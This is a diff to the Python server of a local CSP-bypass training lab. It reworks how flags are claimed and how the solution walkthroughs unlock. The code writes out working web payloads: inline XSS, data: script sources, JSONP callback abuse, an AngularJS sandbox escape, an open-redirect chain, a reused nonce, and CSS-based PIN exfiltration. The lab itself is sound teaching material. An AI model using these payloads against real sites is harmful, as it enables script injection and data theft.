@@ -198,6 +198,59 @@ def q_link(cid, param, value, prefix=""):
     return f"{prefix}/ch/{cid}/?{param}={urllib.parse.quote(str(value), safe='')}"
 
 
+def claim_js(cid):
+    return (
+        "fetch('/api/claim',{method:'POST',headers:{'Content-Type':'application/json'},"
+        "body:JSON.stringify({c:'" + str(cid) + "'})}).then(r=>r.json()).then(d=>alert(d.flag))"
+    )
+
+
+def locked_inst_hint(cid):
+    if cid in ("06", "08", "09"):
+        body = (
+            "This challenge blocks inline scripts, but its JSONP endpoint runs attacker-chosen "
+            "callback code in this page. Load the allowed JSONP endpoint from this challenge with "
+            "a callback such as <code>alert</code> — the endpoint hands the flag to that callback (and "
+            "sets <code>document.cookie</code>) only for requests coming from this challenge page."
+        )
+    elif cid == "13":
+        body = (
+            "No JavaScript is needed. Leak the secret PIN one digit at a time with CSS attribute "
+            "selectors and CDN requests. When the full 4-digit PIN reaches the leak log, the flag "
+            "is set in <code>document.cookie</code>."
+        )
+    else:
+        body = (
+            "To capture the flag, get JavaScript execution in this challenge and call the lab claim "
+            "API with this challenge id. It returns the flag and sets the challenge-scoped "
+            "<code>flag</code> cookie:"
+            + code_block(claim_js(cid))
+        )
+    return '<div class="locked-note"><strong>🔒 Solution locked.</strong> Submit the correct flag to unlock the full ' \
+           'step-by-step payload.</div><p class="hint">' + body + '</p>'
+
+
+def flag_card_hint(cid):
+    if cid == "13":
+        return (
+            "Leak the full 4-digit PIN to the CDN <code>/leak</code> endpoint. The full leak sets "
+            "this challenge's flag in <code>document.cookie</code>. Run <code>document.cookie</code> in the "
+            "Console, then paste the flag below to verify it and mark the challenge solved."
+        )
+    if cid in ("06", "08", "09"):
+        return (
+            "Once your JSONP payload executes, the callback displays the flag and sets "
+            "<code>document.cookie</code>. Run <code>document.cookie</code> in the Console if needed, "
+            "then paste the flag below to verify it and mark the challenge solved."
+        )
+    return (
+        "The flag is not sent on page load. Once your exploit runs JavaScript in this page, have it "
+        "call <code>/api/claim</code> (<code>POST</code> JSON <code>&#123;\"c\":\"" + esc(cid) + "\"&#125;</code>) — "
+        "the response contains the flag and sets <code>document.cookie</code>. Run <code>document.cookie</code> "
+        "in the Console, then paste the flag below to verify it and mark the challenge solved."
+    )
+
+
 def inst(why, steps=None, payload=None, payload_label="Payload", try_url=None,
          try_label="Run this payload", note=None, extra=None):
     parts = [f'<p class="why">{why}</p>']
@@ -213,7 +266,7 @@ def inst(why, steps=None, payload=None, payload_label="Payload", try_url=None,
         parts.append(f'<div class="note">{note}</div>')
     if extra:
         parts.append(extra)
-    return "".join(parts)
+    return {"why": f'<p class="why">{why}</p>', "full": "".join(parts)}
 
 
 def shell(*, cid, title, diff, summary, learn, policy_display, inst_html, target_html,
@@ -223,6 +276,22 @@ def shell(*, cid, title, diff, summary, learn, policy_display, inst_html, target
     banner_hidden = "" if solved else " hidden"
     pill_cls = "pill solved" if solved else "pill"
     pill_text = "SOLVED ✅" if solved else "Not solved"
+    if isinstance(inst_html, dict):
+        if solved:
+            inst_body = inst_html["full"]
+            inst_summary = "Show Inst"
+            inst_cls = "inst card"
+        else:
+            inst_body = inst_html["why"] + locked_inst_hint(cid)
+            inst_summary = "Show Inst (locked 🔒)"
+            inst_cls = "inst card locked"
+    else:
+        inst_body = inst_html
+        inst_summary = "Show Inst"
+        inst_cls = "inst card"
+    banner_text = ("✅ Solved — nice work! Show Inst contains the full explanation and payload."
+                   if solved else "✅ Solved — nice work! Reload to unlock the full Show Inst.")
+    flag_hint = flag_card_hint(cid)
     return f"""<!doctype html>
 <html lang="en">
 <head>
@@ -252,11 +321,11 @@ def shell(*, cid, title, diff, summary, learn, policy_display, inst_html, target
       <span>{esc(policy_label)}</span>
       <pre>{esc(policy_display)}</pre>
     </div>
-    <div id="solved-banner" class="solved-banner"{banner_hidden}>✅ Solved — nice work! Open <b>Show Inst</b> to check the explanation and make sure you know why.</div>
+    <div id="solved-banner" class="solved-banner"{banner_hidden}>{banner_text}</div>
   </section>
-  <details class="inst card">
-    <summary>Show Inst</summary>
-    <div class="inst-body">{inst_html}</div>
+  <details class="{inst_cls}">
+    <summary>{inst_summary}</summary>
+    <div class="inst-body">{inst_body}</div>
   </details>
   <section class="app card">
     <div class="app-bar"><span class="dot"></span><span>Target app</span><span class="url">/ch/{esc(cid)}/</span></div>
@@ -264,8 +333,7 @@ def shell(*, cid, title, diff, summary, learn, policy_display, inst_html, target
   </section>
   <section class="card flag-card" id="flag-card">
     <h2>🚩 Capture the flag</h2>
-    <p class="hint">This challenge stores its flag in <code>document.cookie</code>. Open DevTools → Console, run
-    <code>document.cookie</code>, then paste the flag below to verify it and mark the challenge solved.</p>
+    <p class="hint">{flag_hint}</p>
     <form id="flag-form" class="lab-form flag-form" data-cid="{esc(cid)}">
       <label for="flag-input">Challenge {esc(cid)} flag (format <code>401EG&#123;...&#125;</code>)</label>
       <div class="row">
@@ -290,19 +358,21 @@ def header_policy(policy):
 def build_01(params, host):
     q = one(params, "q")
     policy = "default-src 'self'; script-src 'none'; img-src 'self'; connect-src 'self'"
-    payload = "<script>win()</script>"
+    payload = f"<script>{claim_js('01')}</script>"
     inst_html = inst(
         why="The policy is sent as <code>Content-Security-Policy-<b>Report-Only</b></code>. Browsers only "
             "<i>report</i> violations to the console/report-uri — they <b>never block anything</b>. Teams enable "
             "Report-Only while testing a policy and sometimes ship it to production by mistake.",
         steps=[
             "Look at the policy line: the header name ends with <code>-Report-Only</code>.",
-            "Fire any ordinary inline XSS payload. It executes normally, even though the console shows a CSP violation report.",
+            "Fire any ordinary inline XSS payload that claims the flag with <code>/api/claim</code>. It executes "
+            "normally, even though the console shows a CSP violation report.",
         ],
         payload=payload,
         try_url=q_link("01", "q", payload),
         note="Open DevTools → Console after clicking: you will see a violation <i>report</i> for the inline script, "
-             "but the alert already fired. Report-Only is telemetry, not enforcement.",
+             "but the flag alert already fired and <code>document.cookie</code> now holds the flag. Report-Only is "
+             "telemetry, not enforcement.",
     )
     target = echo_target(q, cid="01")
     return ({"Content-Security-Policy-Report-Only": policy}, shell(
@@ -317,19 +387,20 @@ def build_01(params, host):
 def build_02(params, host):
     q = one(params, "q")
     policy = "default-src 'self'; script-src 'self' 'unsafe-inline'; img-src 'self'; connect-src 'self'"
-    payload = "<script>win()</script>"
+    payload = f"<script>{claim_js('02')}</script>"
     inst_html = inst(
         why="<code>script-src</code> contains <code>'unsafe-inline'</code> and there is <b>no nonce, hash or "
             "<code>'strict-dynamic'</code></b> in the policy. Inline scripts and inline event handlers are allowed.",
         steps=[
             "Confirm the policy says <code>'unsafe-inline'</code> and has no nonce/hash/strict-dynamic.",
-            "Inject a plain inline script (or an event handler such as <code>&lt;img src=x onerror=\"win()\"&gt;</code>).",
+            "Inject a plain inline script that calls <code>/api/claim</code> (or an inline event handler such as "
+            "<code>&lt;img src=x onerror=\"…\"&gt;</code>).",
         ],
         payload=payload,
         try_url=q_link("02", "q", payload),
         note="CTF trap: if the policy also contained a <code>'nonce-…'</code>, a hash, or <code>'strict-dynamic'</code>, "
              "browsers would <b>silently ignore</b> <code>'unsafe-inline'</code>. Always check for a nonce first. "
-             "Other inline vectors: <code>&lt;img src=x onerror=\"win()\"&gt;</code>, <code>&lt;svg onload=win()&gt;</code>.",
+             "Other inline vectors: <code>&lt;img src=x onerror=\"…\"&gt;</code>, <code>&lt;svg onload=…&gt;</code>.",
     )
     target = echo_target(q, cid="02")
     return ({"Content-Security-Policy": policy}, shell(
@@ -344,7 +415,7 @@ def build_02(params, host):
 def build_03(params, host):
     name = one(params, "name")
     policy = "default-src 'self'; script-src 'self'; img-src 'self'; connect-src 'self'"
-    payload = '"><script>win()</script>'
+    payload = f'"><script>{claim_js("03")}</script>'
     inst_html = inst(
         why="A CSP delivered in <code>&lt;meta http-equiv=\"Content-Security-Policy\"&gt;</code> only applies to "
             "content the browser parses <b>after</b> that meta tag. This app prints your name into "
@@ -390,9 +461,9 @@ def build_03(params, host):
 def build_04(params, host):
     code = one(params, "code")
     policy = "default-src 'self'; script-src 'self' 'unsafe-eval'; img-src 'self'; connect-src 'self'"
-    payload = "win()"
+    payload = claim_js("04") + ";"
     inst_html = inst(
-        why="Inline <code>&lt;script&gt;win()&lt;/script&gt;</code> is blocked (no <code>'unsafe-inline'</code>), but "
+        why="Inline <code>&lt;script&gt;</code> tags are blocked (no <code>'unsafe-inline'</code>), but "
             "<code>script-src</code> allows <code>'unsafe-eval'</code>. This app has a debug calculator that passes the "
             "<code>?code=</code> parameter straight to <code>eval()</code>.",
         steps=[
@@ -402,7 +473,7 @@ def build_04(params, host):
         ],
         payload=payload,
         try_url=q_link("04", "code", payload),
-        note="Alternatives that also work here: <code>Function('win()')()</code>, <code>setTimeout('win()', 0)</code>, "
+        note="Alternatives that also work here: <code>Function(\"…\")()</code>, <code>setTimeout(\"…\", 0)</code>, "
              "<code>eval(atob('…'))</code>. On a page without <code>'unsafe-eval'</code>, those calls throw a CSP error. "
              "Also note: this challenge has no HTML injection at all — CSP only restricts execution, it does not fix "
              "dangerous sinks like eval.",
@@ -427,7 +498,7 @@ def build_04(params, host):
 def build_05(params, host):
     q = one(params, "q")
     policy = "default-src 'self'; script-src 'self' data:; img-src 'self'; connect-src 'self'"
-    payload = '<script src="data:text/javascript,win()"></script>'
+    payload = f'<script src="data:text/javascript,{claim_js("05")}"></script>'
     inst_html = inst(
         why="<code>script-src</code> includes the scheme <code>data:</code>. That means a script element may load its "
             "entire code from a <code>data:</code> URL, which is attacker-controlled.",
@@ -455,7 +526,7 @@ def build_05(params, host):
 def build_06(params, host):
     q = one(params, "q")
     policy = "default-src 'self'; script-src 'self' " + CDN_SP + "; img-src 'self'; connect-src 'self'"
-    payload = f'<script src="{CDN}/jsonp?callback=win"></script>'
+    payload = f'<script src="{CDN}/jsonp?callback=alert"></script>'
     inst_html = inst(
         why="The host allowlist includes the third-party CDN <code>http://localhost:8001</code>. That CDN exposes a "
             "JSONP endpoint (<code>/jsonp?callback=NAME</code>) that wraps its JSON in an arbitrary JavaScript "
@@ -465,7 +536,7 @@ def build_06(params, host):
             "analytics, user content).",
             "Load the allowlisted origin directly (the lab CDN lists its endpoints) and find <code>/jsonp?callback=</code>.",
             "Inject a script tag pointing at the JSONP URL. The browser sees a script from an allowed host and runs it; "
-            "the response calls <code>win({...})</code>.",
+            "the response calls your callback with the flag when requested from this challenge page.",
         ],
         payload=payload,
         try_url=q_link("06", "q", payload),
@@ -489,7 +560,7 @@ def build_07(params, host):
     q = one(params, "q")
     policy = f"script-src 'self' {CDN_SP} 'unsafe-eval'; img-src 'self'; connect-src 'self'"
     payload = f"""<script src="{CDN}/angular.min.js"></script>
-<div ng-app>{{{{constructor.constructor('win()')()}}}}</div>"""
+<div ng-app>{{{{constructor.constructor("{claim_js('07')}")()}}}}</div>"""
     inst_html = inst(
         why="The allowlist trusts the CDN at <code>localhost:8001</code>, and that CDN hosts <b>AngularJS 1.6.9</b> "
             "(<code>/angular.min.js</code>). Any HTML you inject is compiled by Angular if it lands in an "
@@ -501,9 +572,9 @@ def build_07(params, host):
             "Notice the app does not load Angular itself — but the CDN hosts it and the security policy trusts the CDN.",
             "Inject a script tag loading Angular from the CDN, plus an <code>ng-app</code> element containing an Angular "
             "expression. Both are part of the initial HTML parse, so Angular bootstraps on DOMContentLoaded.",
-            "The expression <code>{{constructor.constructor('win()')()}}</code> evaluates in the Angular scope: "
+            "The expression <code>{{constructor.constructor(\"…\")()}}</code> evaluates in the Angular scope: "
             "<code>constructor</code> resolves to Object, its <code>constructor</code> is Function, and calling it with "
-            "a string executes that JavaScript.",
+            "a string executes that JavaScript — here the string calls <code>/api/claim</code>.",
         ],
         payload=payload,
         try_url=q_link("07", "q", payload),
@@ -525,8 +596,8 @@ def build_07(params, host):
 def build_08(params, host):
     q = one(params, "q")
     policy = f"default-src 'self'; script-src {TRUSTED_SP}; img-src 'self'; connect-src 'self'"
-    payload = '<script src="/trusted/go?to=/api/jsonp?callback=win"></script>'
-    blocked = '<script src="/api/jsonp?callback=win"></script>'
+    payload = '<script src="/trusted/go?to=/api/jsonp?callback=alert"></script>'
+    blocked = '<script src="/api/jsonp?callback=alert"></script>'
     inst_html = inst(
         why="<code>script-src</code> only allows script URLs whose path starts with <code>/trusted/</code> on this origin "
             "(a path-based allowlist). The same origin also has a JSONP endpoint at <code>/api/jsonp</code>, but that "
@@ -538,10 +609,10 @@ def build_08(params, host):
             "Try the obvious same-origin JSONP payload directly — the browser blocks it because <code>/api/jsonp</code> is "
             "not under the allowed path <code>/trusted/</code>.",
             "Find something under the allowed path that the server can be told to redirect to a different path: the open "
-            "redirect <code>/trusted/go?to=/api/jsonp?callback=win</code>.",
+            "redirect <code>/trusted/go?to=/api/jsonp?callback=alert</code>.",
             "Inject a script whose src is the allowed redirect URL. The initial request matches the path allowlist; after "
-            "the 302 to <code>/api/jsonp?callback=win</code>, the redirect target is same-origin so it passes and the JSONP "
-            "response executes.",
+            "the 302 to <code>/api/jsonp?callback=alert</code>, the redirect target is same-origin so it passes and the "
+            "JSONP response executes with the flag.",
         ],
         payload=payload,
         try_url=q_link("08", "q", payload),
@@ -567,7 +638,7 @@ def build_08(params, host):
 def build_09(params, host):
     q = one(params, "q")
     policy = "default-src 'self'; script-src 'self'; img-src 'self'; connect-src 'self'"
-    payload = '<script src="/api/jsonp?callback=win"></script>'
+    payload = '<script src="/api/jsonp?callback=alert"></script>'
     inst_html = inst(
         why="<code>script-src 'self'</code> allows any script URL on the same origin. That is much broader than “my "
             "static bundle”: it includes every same-origin endpoint that can be made to return JavaScript. This app "
@@ -576,13 +647,14 @@ def build_09(params, host):
             "‘self’ means the whole origin, including APIs, uploads and dynamic routes.",
             "Find a same-origin endpoint that returns attacker-influenced JavaScript — here the JSONP callback is "
             "reflected into the response.",
-            "Inject a script tag pointing at that same-origin URL; the callback runs in the page origin.",
+            "Inject a script tag pointing at that same-origin URL; the callback runs in the page origin and the "
+            "challenge page's JSONP response hands back the flag.",
         ],
         payload=payload,
         try_url=q_link("09", "q", payload),
         note="Other common 'self' bypasses: JSONP APIs, user-uploaded files served with a JS-ish MIME type when "
              "<code>X-Content-Type-Options: nosniff</code> is missing, and same-origin scripts with gadgets. "
-             "Try <code>?callback=alert</code> to pass the JSON straight into alert.",
+             "Try <code>?callback=console.log</code> to log the response in the console as well.",
     )
     target = echo_target(q, cid="09")
     return ({"Content-Security-Policy": policy}, shell(
@@ -641,7 +713,7 @@ def build_10(params, host):
 def build_11(params, host):
     q = one(params, "q")
     policy = f"script-src 'nonce-{STATIC_NONCE}' 'strict-dynamic'; img-src 'self'; connect-src 'self'"
-    payload = f'<script nonce="{STATIC_NONCE}">win()</script>'
+    payload = f'<script nonce="{STATIC_NONCE}">{claim_js("11")}</script>'
     inst_html = inst(
         why="The policy looks strong: nonce + <code>'strict-dynamic'</code>. But the nonce value is "
             "<b>hardcoded and identical on every response</b> (check with the command below). A nonce only prevents "
@@ -685,7 +757,7 @@ def build_12(params, host):
             "happens inside a nonce'd trusted script, <code>'strict-dynamic'</code> lets the new script load from "
             "<i>any</i> origin — including the CDN.",
         steps=[
-            "Confirm that straightforward HTML injection is dead: an inline <code>&lt;script&gt;win()&lt;/script&gt;</code> "
+            "Confirm that straightforward HTML injection is dead: an inline <code>&lt;script&gt;alert(1)&lt;/script&gt;</code> "
             "in the search box is blocked because it has no valid nonce (and you cannot predict the per-response nonce).",
             "Read the trusted scripts on the page. The widget loader is nonce'd and turns the <code>widget</code> query "
             "parameter into a script tag — a classic trusted-loader gadget.",
@@ -697,8 +769,8 @@ def build_12(params, host):
         try_label="Run widget payload",
         extra=(
             '<div class="payload-head"><span>What fails (inline HTML injection, no nonce)</span>'
-            '<a class="btn" href="' + esc(q_link("12", "q", "<script>win()</script>")) + '">Try inline XSS (blocked ❌)</a>'
-            '</div>' + code_block("<script>win()</script>")
+            '<a class="btn" href="' + esc(q_link("12", "q", "<script>alert(1)</script>")) + '">Try inline XSS (blocked ❌)</a>'
+            '</div>' + code_block("<script>alert(1)</script>")
         ),
         note="Lesson: under strict-dynamic, stop looking for weak host allowlists. Find a nonce'd/hash'd script that "
              "creates scripts, injects HTML that runs scripts, or evaluates attacker data (DOM XSS gadgets, loaders, "
@@ -752,7 +824,8 @@ def build_13(params, host):
             "attribute. Only the matching rule fires, so exactly one <code>/leak?d=&lt;digit&gt;</code> request appears.",
             "Read the leaked <code>d</code> value — that is the first digit. Use the generator snippet below with that "
             "prefix to build the next round (rules for <code>40</code>…<code>49</code>), submit it, and see which one hits.",
-            "Repeat for each digit. When your prefix reaches all 4 digits and leaks the full PIN, the lab marks Challenge 13 SOLVED.",
+            "Repeat for each digit. When your prefix reaches all 4 digits and leaks the full PIN, the flag is "
+            "written to <code>document.cookie</code> — run it in the Console and submit the flag to mark the challenge solved.",
         ],
         payload=round1,
         payload_label="Round 1 payload (guesses the first digit 0–9)",
@@ -857,15 +930,15 @@ def build_dashboard():
     <ul class="kbd-list">
       <li>Open a challenge, then either type/paste a payload into the target app's form or click the
       <b>Run this payload</b> button inside <b>Show Inst</b>.</li>
-      <li>Exploit payloads call <code>win()</code>, a small lab helper that beacons the server and then pops an alert.
-      In a real target you would use <code>alert(document.domain)</code>, cookie theft, etc.</li>
-      <li>When the beacon arrives, the challenge flips to <b>SOLVED ✅</b> automatically. Use
+      <li>Exploit payloads run in the challenge page: JS payloads call the lab claim API to receive the
+      hidden flag and set the challenge-scoped <code>flag</code> cookie. In a real target you would use
+      <code>alert(document.domain)</code>, cookie theft, etc.</li>
+      <li>On success the flag is shown in an alert and/or stored in <code>document.cookie</code>. Run
+      <code>document.cookie</code> in the Console, paste the flag into <b>Capture the flag</b>, and submit it to
+      mark the challenge <b>SOLVED ✅</b>. <b>Show Inst</b> stays locked until the flag is submitted. Use
       <a href="/api/reset">Reset progress</a> to start over.</li>
-      <li>Each challenge also sets a leetspeak joke flag in <code>document.cookie</code>. Run
-      <code>document.cookie</code> in the Console, then submit it in the <b>Capture the flag</b> card —
-      correct flags are verified by <code>/api/check</code> and mark the challenge solved.</li>
-      <li>Challenge 13 is blind CSS exfiltration: it is solved when your CSS leaks the full 4-digit secret PIN to the
-      CDN. Sneak a look at the <a href="/leaks">leak log</a> while you iterate.</li>
+      <li>Challenge 13 is blind CSS exfiltration: leaking the full 4-digit secret PIN to the CDN sets the flag
+      cookie. Sneak a look at the <a href="/leaks">leak log</a> while you iterate, then submit the flag.</li>
       <li>Keep DevTools open on the Console tab while testing — blocked loads show the exact CSP directive that refused them.</li>
     </ul>
   </section>
@@ -1025,12 +1098,26 @@ def evil_js(cid):
     return (
         "(function () {\n"
         "  var id = " + json.dumps(cid) + ";\n"
-        "  (new Image()).src = location.origin + '/api/win?c=' + encodeURIComponent(id) + '&t=' + Date.now();\n"
-        "  setTimeout(function () {\n"
-        "    try { alert('CSP BYPASSED \u2705 \u2014 external script executed (id ' + id + ')'); } catch (e) {}\n"
-        "  }, 30);\n"
+        "  fetch(location.origin + '/api/claim', {\n"
+        "    method: 'POST',\n"
+        "    headers: { 'Content-Type': 'application/json' },\n"
+        "    body: JSON.stringify({ c: id })\n"
+        "  }).then(function (r) { return r.json(); }).then(function (d) {\n"
+        "    if (d && d.flag) alert('CSP BYPASSED \u2705 \u2014 flag: ' + d.flag);\n"
+        "    else alert('CSP BYPASSED \u2705 \u2014 external script executed, but claim failed');\n"
+        "  }).catch(function () {\n"
+        "    alert('CSP BYPASSED \u2705 \u2014 external script executed (id ' + id + ')');\n"
+        "  });\n"
         "})();\n"
     )
+
+
+def jsonp_js_response(cb, payload, flag=None, cid=None):
+    prefix = ""
+    if flag and cid:
+        cookie = f"flag={flag}; Path=/ch/{cid}/; SameSite=Lax"
+        prefix = "document.cookie=" + json.dumps(cookie) + ";"
+    return prefix + cb + "(" + json.dumps(payload) + ");\n"
 
 
 # --------------------------------------------------------------------------- HTTP handlers
@@ -1089,6 +1176,62 @@ class BaseLabHandler(BaseHTTPRequestHandler):
         except (BrokenPipeError, ConnectionResetError):
             pass
 
+    def do_POST(self):
+        parts = urllib.parse.urlsplit(self.path)
+        path = parts.path
+        params = urllib.parse.parse_qs(parts.query, keep_blank_values=True)
+        try:
+            self.route_post(path, params)
+        except (BrokenPipeError, ConnectionResetError):
+            pass
+
+    def referer_path(self):
+        ref = self.headers.get("Referer", "")
+        if not ref:
+            return ""
+        try:
+            return urllib.parse.urlsplit(ref).path
+        except ValueError:
+            return ""
+
+    def read_json_body(self):
+        try:
+            length = int(self.headers.get("Content-Length", "0") or "0")
+        except ValueError:
+            length = 0
+        if length <= 0 or length > 8192:
+            return None
+        raw = self.rfile.read(length)
+        try:
+            data = json.loads(raw.decode("utf-8"))
+        except (ValueError, UnicodeDecodeError):
+            return None
+        return data if isinstance(data, dict) else None
+
+    def handle_claim(self):
+        content_type = (self.headers.get("Content-Type", "") or "").split(";", 1)[0].strip().lower()
+        body = self.read_json_body()
+        cid = str(body.get("c", "")) if body else ""
+        valid = (
+            content_type == "application/json"
+            and cid in FLAGS
+            and self.referer_path() == f"/ch/{cid}/"
+        )
+        if not valid:
+            self._send(403, json.dumps({"error": "claim must be a POST from the matching challenge page"}),
+                       content_type="application/json; charset=utf-8")
+            return
+        flag = FLAGS[cid]
+        headers = {"Set-Cookie": f"flag={flag}; Path=/ch/{cid}/; SameSite=Lax"}
+        self._send(200, json.dumps({"flag": flag}), headers=headers,
+                   content_type="application/json; charset=utf-8")
+
+    def route_post(self, path, params):
+        if path == "/api/claim":
+            self.handle_claim()
+        else:
+            self._send(405, "Method Not Allowed", headers={"Allow": "GET, HEAD"})
+
     def route_main(self, path, raw_query, params, host):
         # dashboard + lab assets
         if path in ("/", "/index.html"):
@@ -1116,11 +1259,14 @@ class BaseLabHandler(BaseHTTPRequestHandler):
                 mark_solved(cid)
             self._send(200, json.dumps({"correct": correct}), content_type="application/json; charset=utf-8")
             return
-        if path == "/api/win":
-            cid = one(params, "c")
-            if cid in BUILDERS:
-                mark_solved(cid)
-            self._send(200, GIF, content_type="image/gif")
+        if path == "/api/leak":
+            d = one(params, "d")
+            with LOCK:
+                LEAKS.append({"time": time.time(), "query": raw_query, "d": d})
+            headers = {}
+            if d == PIN:
+                headers["Set-Cookie"] = f"flag={FLAGS['13']}; Path=/ch/13/; SameSite=Lax"
+            self._send(200, GIF, headers=headers, content_type="image/gif")
             return
         if path == "/api/reset":
             reset_state()
@@ -1132,9 +1278,20 @@ class BaseLabHandler(BaseHTTPRequestHandler):
                 self._send(400, "/* callback must be a simple JS identifier */",
                            content_type="application/javascript; charset=utf-8")
                 return
-            payload = {"endpoint": "/api/jsonp", "ok": True,
-                       "hint": "same-origin JSONP callback executed in the page origin"}
-            body = cb + "(" + json.dumps(payload) + ");\n"
+            ref = self.referer_path()
+            if ref == "/ch/08/":
+                jsonp_cid = "08"
+            elif ref == "/ch/09/":
+                jsonp_cid = "09"
+            else:
+                jsonp_cid = None
+            if jsonp_cid:
+                flag = FLAGS[jsonp_cid]
+                body = jsonp_js_response(cb, flag, flag=flag, cid=jsonp_cid)
+            else:
+                payload = {"endpoint": "/api/jsonp", "ok": True,
+                           "hint": "same-origin JSONP callback executed in the page origin"}
+                body = jsonp_js_response(cb, payload)
             self._send(200, body, content_type="application/javascript; charset=utf-8")
             return
         if path == "/leaks":
@@ -1172,7 +1329,7 @@ class BaseLabHandler(BaseHTTPRequestHandler):
             cid = m.group(1)
             headers, body = BUILDERS[cid](params, host)
             out_headers = dict(headers)
-            out_headers["Set-Cookie"] = f"flag={FLAGS[cid]}; Path=/ch/{cid}/; SameSite=Lax"
+            out_headers["Referrer-Policy"] = "unsafe-url"
             self._send(200, body, headers=out_headers)
             return
 
@@ -1190,6 +1347,9 @@ class BaseLabHandler(BaseHTTPRequestHandler):
 
 class CdnHandler(BaseLabHandler):
     server_version = "CSPLabCDN/1.0"
+
+    def route_post(self, path, params):
+        self._send(405, "Method Not Allowed", headers={"Allow": "GET, HEAD"})
 
     def route_main(self, path, raw_query, params, host):
         if path == "/favicon.ico":
@@ -1216,9 +1376,13 @@ class CdnHandler(BaseLabHandler):
                 self._send(400, "/* callback must be a simple JS identifier */",
                            content_type="application/javascript; charset=utf-8")
                 return
-            payload = {"provider": "fake-cdn", "ok": True,
-                       "hint": "JSONP endpoint on an allowlisted origin — callback executed!"}
-            body = cb + "(" + json.dumps(payload) + ");\n"
+            if self.referer_path() == "/ch/06/":
+                flag = FLAGS["06"]
+                body = jsonp_js_response(cb, flag, flag=flag, cid="06")
+            else:
+                payload = {"provider": "fake-cdn", "ok": True,
+                           "hint": "JSONP endpoint on an allowlisted origin — callback executed!"}
+                body = jsonp_js_response(cb, payload)
             self._send(200, body, content_type="application/javascript; charset=utf-8")
             return
         if path == "/angular.min.js":
@@ -1232,13 +1396,9 @@ class CdnHandler(BaseLabHandler):
             self._send(200, evil_js("10"), content_type="application/javascript; charset=utf-8")
             return
         if path == "/leak":
-            d = one(params, "d")
-            entry = {"time": time.time(), "query": raw_query, "d": d}
-            with LOCK:
-                LEAKS.append(entry)
-            if d == PIN:
-                mark_solved("13")
-            self._send(200, GIF, content_type="image/gif")
+            # Cross-origin CSS background-image request lands here. Redirect it to the app
+            # origin's /api/leak so the state/log and flag cookie live with the app.
+            self._redirect(APP_LOCAL + "/api/leak" + (("?" + raw_query) if raw_query else ""))
             return
         self._not_found()
 
